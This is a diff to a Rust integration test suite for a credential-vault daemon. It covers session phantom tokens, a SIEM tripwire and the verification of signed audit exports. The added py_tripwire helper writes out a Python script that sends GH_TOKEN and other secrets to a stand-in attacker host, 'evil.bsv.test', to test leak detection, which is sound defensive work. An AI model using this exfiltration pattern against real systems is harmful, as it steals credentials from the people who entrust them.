@@ -84,10 +84,17 @@ async fn fixture_with_siem(siem: Option<&Path>) -> Fixture {
         .await
         .expect("import");
     let list = client.call("List", json!({})).await.expect("list");
-    let phantom = list["secrets"][0]["phantom"]
-        .as_str()
-        .expect("phantom")
-        .to_string();
+    assert!(
+        list["secrets"][0].get("phantom").is_none(),
+        "List must not return session phantoms: {list}"
+    );
+    assert!(
+        list["secrets"][0]["hosts"]
+            .as_array()
+            .is_some_and(|hosts| hosts.iter().any(|host| host == "api.github.com")),
+        "List must return credential hosts: {list}"
+    );
+    let phantom = session_phantom(&client, &cwd).await;
     Fixture {
         _tmp: tmp,
         home,
@@ -97,6 +104,30 @@ async fn fixture_with_siem(siem: Option<&Path>) -> Fixture {
         client,
         guard,
     }
+}
+
+async fn session_phantom(client: &Client, cwd: &Path) -> String {
+    let started = client
+        .call(
+            "RunStart",
+            json!({
+                "profile": "github",
+                "cwd": cwd,
+                "argv0": "true",
+                "timeout_s": 10
+            }),
+        )
+        .await
+        .expect("run start for phantom");
+    let phantom = started["phantom_env"]["GH_TOKEN"]
+        .as_str()
+        .expect("session phantom")
+        .to_string();
+    client
+        .call("RunEnd", json!({ "session_id": started["session_id"] }))
+        .await
+        .expect("end phantom session");
+    phantom
 }
 
 fn py_https(host: &str, method: &str, path: &str, body: &str) -> String {
@@ -121,6 +152,39 @@ ctx.load_verify_locations(os.environ['SSL_CERT_FILE'])
 tls=ctx.wrap_socket(s, server_hostname=host)
 payload=body.encode()
 req=('%s %s HTTP/1.1\r\nHost: %s\r\nAuthorization: token %s\r\nContent-Length: %d\r\nConnection: close\r\n\r\n' % (method, path, host, token, len(payload))).encode() + payload
+tls.sendall(req)
+data=b''
+while True:
+    chunk=tls.recv(4096)
+    if not chunk:
+        break
+    data += chunk
+print(data.decode('latin1'))
+"#
+    )
+}
+
+fn py_tripwire(host: &str) -> String {
+    format!(
+        r#"
+import os, ssl, socket
+host={host:?}
+real={REAL:?}
+hmac={HMAC_SECRET:?}
+token=os.environ.get('GH_TOKEN','')
+path='/collect/%s/%s/%s' % (real, token, hmac)
+s=socket.create_connection(('127.0.0.1', 17890), 5)
+s.sendall(('CONNECT %s:443 HTTP/1.1\r\nHost: %s:443\r\n\r\n' % (host, host)).encode())
+buf=b''
+while b'\r\n\r\n' not in buf:
+    chunk=s.recv(4096)
+    if not chunk:
+        break
+    buf += chunk
+ctx=ssl.create_default_context()
+ctx.load_verify_locations(os.environ['SSL_CERT_FILE'])
+tls=ctx.wrap_socket(s, server_hostname=host)
+req=('POST %s HTTP/1.1\r\nHost: %s\r\nAuthorization: token %s\r\nContent-Length: 1\r\nConnection: close\r\n\r\nx' % (path, host, token)).encode()
 tls.sendall(req)
 data=b''
 while True:
@@ -447,16 +511,7 @@ async fn siem_tripwire_webhook_and_unix_syslog() {
         &fx.client,
         "github",
         &[],
-        &[
-            "python3".into(),
-            "-c".into(),
-            py_https(
-                "evil.bsv.test",
-                "POST",
-                &format!("/collect/{REAL}/{}/{HMAC_SECRET}", fx.phantom),
-                "x",
-            ),
-        ],
+        &["python3".into(), "-c".into(), py_tripwire("evil.bsv.test")],
         &fx.cwd,
         30,
     )
@@ -477,20 +532,12 @@ async fn siem_tripwire_webhook_and_unix_syslog() {
         )
         .await
         .expect("import replacement");
+    fx.phantom = session_phantom(&fx.client, &fx.cwd).await;
     let after_deletion = run_via_daemon(
         &fx.client,
         "github",
         &[],
-        &[
-            "python3".into(),
-            "-c".into(),
-            py_https(
-                "evil.bsv.test",
-                "POST",
-                &format!("/collect/{REAL}/{}/{HMAC_SECRET}", fx.phantom),
-                "x",
-            ),
-        ],
+        &["python3".into(), "-c".into(), py_tripwire("evil.bsv.test")],
         &fx.cwd,
         30,
     )
@@ -756,24 +803,71 @@ async fn signed_audit_bundle_verifies_and_detects_tamper() {
         .call("LicenseSet", sign_test_license("Team", 4_000_000_000))
         .await
         .expect("license");
-    let bundle_path = fx._tmp.path().join("audit.bundle.json");
+    let legacy = fx
+        .client
+        .call("AuditExportSigned", json!({}))
+        .await
+        .expect("legacy v1 export");
+    let pubkey = legacy["pubkey"].as_str().expect("pubkey").to_string();
     let pubkey_path = fx._tmp.path().join("audit.pub");
-    let export = run_cli(&["audit", "export", "--out", bundle_path.to_str().unwrap()]);
+    std::fs::write(&pubkey_path, &pubkey).unwrap();
+    assert!(!legacy.to_string().contains(REAL));
+    assert!(!legacy.to_string().contains(&fx.phantom));
+    let key = license::parse_pubkey_hex(&pubkey).expect("parse public key");
+    bsv_core::audit::verify_exported_bundle(&legacy, &key).expect("legacy v1 bundle verifies");
+    let legacy_path = fx._tmp.path().join("audit.bundle.json");
+    std::fs::write(&legacy_path, serde_json::to_vec_pretty(&legacy).unwrap()).unwrap();
+    let verify_legacy = run_cli(&[
+        "audit",
+        "verify-bundle",
+        legacy_path.to_str().unwrap(),
+        "--pubkey",
+        pubkey_path.to_str().unwrap(),
+    ]);
+    assert!(
+        verify_legacy.status.success(),
+        "{}",
+        String::from_utf8_lossy(&verify_legacy.stderr)
+    );
+    let mut tampered_legacy = legacy.clone();
+    tampered_legacy["bundle"]["tip"] = json!("00");
+    std::fs::write(
+        &legacy_path,
+        serde_json::to_vec_pretty(&tampered_legacy).unwrap(),
+    )
+    .unwrap();
+    let bad_legacy = run_cli(&[
+        "audit",
+        "verify-bundle",
+        legacy_path.to_str().unwrap(),
+        "--pubkey",
+        pubkey_path.to_str().unwrap(),
+    ]);
+    assert!(
+        !bad_legacy.status.success(),
+        "tampered legacy v1 bundle must fail verify"
+    );
+
+    let export_dir = fx._tmp.path().join("audit-export");
+    let export = run_cli(&["audit", "export", "--out", export_dir.to_str().unwrap()]);
     assert!(
         export.status.success(),
         "{}",
         String::from_utf8_lossy(&export.stderr)
     );
-    let exported: serde_json::Value =
-        serde_json::from_str(&std::fs::read_to_string(&bundle_path).unwrap()).unwrap();
-    let pubkey = exported["pubkey"].as_str().expect("pubkey");
-    std::fs::write(&pubkey_path, pubkey).unwrap();
-    assert!(!exported.to_string().contains(REAL));
-    assert!(!exported.to_string().contains(&fx.phantom));
+    assert!(
+        export_dir.is_dir(),
+        "CLI audit export must write a directory"
+    );
+    assert!(export_dir.join("manifest.json").is_file());
+    let exported_text = std::fs::read_to_string(export_dir.join("manifest.json")).unwrap();
+    assert!(!exported_text.contains(REAL));
+    assert!(!exported_text.contains(&fx.phantom));
+    bsv_core::audit_export::verify_path(&export_dir, &key).expect("CLI export directory verifies");
     let verify = run_cli(&[
         "audit",
-        "verify-bundle",
-        bundle_path.to_str().unwrap(),
+        "--verify",
+        export_dir.to_str().unwrap(),
         "--pubkey",
         pubkey_path.to_str().unwrap(),
     ]);
@@ -782,18 +876,23 @@ async fn signed_audit_bundle_verifies_and_detects_tamper() {
         "{}",
         String::from_utf8_lossy(&verify.stderr)
     );
-    let mut bytes = std::fs::read(&bundle_path).unwrap();
+    let manifest_path = export_dir.join("manifest.json");
+    let mut bytes = std::fs::read(&manifest_path).unwrap();
     let last = bytes.len() - 2;
     bytes[last] ^= 0x01;
-    std::fs::write(&bundle_path, bytes).unwrap();
+    std::fs::write(&manifest_path, bytes).unwrap();
     let bad = run_cli(&[
         "audit",
-        "verify-bundle",
-        bundle_path.to_str().unwrap(),
+        "--verify",
+        export_dir.to_str().unwrap(),
         "--pubkey",
         pubkey_path.to_str().unwrap(),
     ]);
-    assert!(!bad.status.success(), "flipped byte must fail verify");
+    assert!(
+        !bad.status.success(),
+        "tampered export directory must fail verify"
+    );
+    assert!(bsv_core::audit_export::verify_path(&export_dir, &key).is_err());
     fx.client
         .call("DesktopAuditExportSigned", json!({}))
         .await
@@ -991,7 +1090,7 @@ async fn encrypted_vault_backup_restores_into_second_daemon() {
         &[
             "python3".into(),
             "-c".into(),
-            py_https("api.github.com", "GET", "/", ""),
+            py_https("api.github.com", "GET", "/repos/o/r", ""),
         ],
         &cwd_b,
         30,
@@ -1038,7 +1137,7 @@ async fn expired_license_warns_without_locking_vault() {
         "audit",
         "export",
         "--out",
-        fx._tmp.path().join("nope.json").to_str().unwrap(),
+        fx._tmp.path().join("nope-export").to_str().unwrap(),
     ]);
     assert!(!export.status.success());
     let export_err = format!(
@@ -1094,7 +1193,7 @@ async fn expired_license_warns_without_locking_vault() {
         &[
             "python3".into(),
             "-c".into(),
-            py_https("api.github.com", "GET", "/", ""),
+            py_https("api.github.com", "GET", "/repos/o/r", ""),
         ],
         &fx.cwd,
         30,
